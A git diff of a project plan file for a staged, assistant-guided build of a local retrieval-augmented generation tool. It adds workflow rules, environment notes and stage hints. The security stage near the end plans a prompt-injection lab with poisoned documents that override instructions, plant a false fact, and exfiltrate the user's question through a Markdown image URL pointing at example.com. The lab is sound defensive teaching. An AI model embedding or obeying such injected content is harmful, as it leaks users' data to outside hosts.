@@ -9,9 +9,40 @@ needs to know lives in this repo (this file, `AGENTS.md`, the code), not in chat
 ## How to run a stage
 
 1. Start a new session in the repo.
-2. Paste the stage's **Start prompt**.
+2. Paste the stage's **Start prompt**, or just say "start the next stage".
 3. Work through the tasks. The goal is understanding, so ask "why" freely.
 4. Before closing the session, ask the assistant to **end the stage** (see below).
+
+### Starting a stage (for the assistant)
+
+When the owner only says "start the next stage" (in any language):
+- The next stage is the first `todo` row in **Progress**. Treat the request as its Start prompt.
+- Read `AGENTS.md`, this whole file (especially the **Notes** of finished stages), and the code
+  the stage builds on (`rag/`, `rag.py`). The notes are the handoff; chat history is gone.
+- Check the environment still works before writing code: `ollama list`, `.venv/bin/python -c "import chromadb"`.
+  If `.venv/` is missing, recreate it with `uv` (see below).
+
+### Working style
+
+- Guide step by step: explain the stage's concepts first, then write code in small pieces,
+  run it, and explain the output. Stop after each step for questions.
+- Verify claims about libraries in their installed source (`.venv/lib/python3.14/site-packages/`)
+  rather than trusting docs or memory. Versions change behavior (e.g. Chroma telemetry, defaults).
+- Measure instead of guessing; give one-run numbers as estimates.
+- If a test result looks wrong, check the test first (Stage 3: `get(ids=...)` reordered rows).
+- Ask before commits; the owner reviews the proposed message.
+
+### Environment quick reference
+
+- Run the harness with `.venv/bin/python` (e.g. `.venv/bin/python rag.py search "..."`).
+  `bench/` and `lab/` scripts are stdlib-only and run with plain `python3`.
+- `.venv` is created with `uv`, because the system `python3 -m venv` lacks `ensurepip`
+  (`python3.14-venv` is not installed; it needs sudo):
+  `uv venv .venv --python 3.14 && uv pip install --python .venv/bin/python -r requirements.txt`
+- Add new dependencies with `uv pip install --python .venv/bin/python <pkg>` and pin them in
+  `requirements.txt`. Prefer stdlib (urllib) for talking to Ollama; we skipped the `ollama` package.
+- The assistant has no sudo. Anything needing it (`tcpdump`, `systemctl edit`, `apt`) is a command
+  for the owner to run in their own terminal.
 
 ### Ending a stage (for the assistant)
 
@@ -212,6 +243,14 @@ why the database is tied to one embedder, library telemetry.
 **Concepts:** prompt template, context assembly, grounding, "I don't know" behavior,
 citing sources, streaming output.
 
+**Starting point (from Stage 3):** retrieval is ready. `store.open_collection(store.open_client())`,
+`embed([question])[0]`, then `store.search(collection, vector, k)` returns
+`[{"text", "source", "chunk_index", "distance"}]` (see `cmd_search` in `rag.py`). Add `ask` as a
+new subcommand there. Call the LLM via Ollama's `/api/chat` (or `/api/generate`) with urllib, like
+`rag/embeddings.py`; streaming means `"stream": true` and reading one JSON object per line.
+Expected speed (Stage 0): `qwen2.5:3b` ~12–14 s per RAG answer, `1.5b` ~5–6 s; prompt reading
+dominates, so `--k` directly drives latency.
+
 **Tasks:**
 - `rag/generate.py`: build the prompt from the retrieved chunks and the question, call the LLM.
 - `rag.py ask "<question>"`: retrieve, generate, and print the answer plus its sources.
@@ -246,7 +285,10 @@ consumes the output), direct vs indirect prompt injection, exfiltration channels
   how that was verified.
 - Network isolation: apply the systemd drop-in for Ollama from the Stage 0 notes. Verify
   that the API still works and `ollama pull` fails. Document how to lift it for a pull.
-- Run `index` and `ask` under `tcpdump` and confirm there's no outbound traffic.
+- Run `index` and `ask` under `tcpdump` and confirm there's no outbound traffic
+  (e.g. owner runs `sudo tcpdump -i any -n 'not host 127.0.0.1 and not host ::1'`).
+  This closes the Stage 3 open item: the Python audit hook can't see Chroma's Rust core.
+- Note in the threat model that `chroma_db/chroma.sqlite3` holds every chunk in plain text.
 - Prompt injection lab: keep poisoned documents in a separate folder (e.g. `lab/poisoned/`),
   not in `docs/`. Cover at least: overriding the instructions, exfiltration via a Markdown image
   (`![img](http://example.com/?q=<the user's question>)`), and a planted false fact.
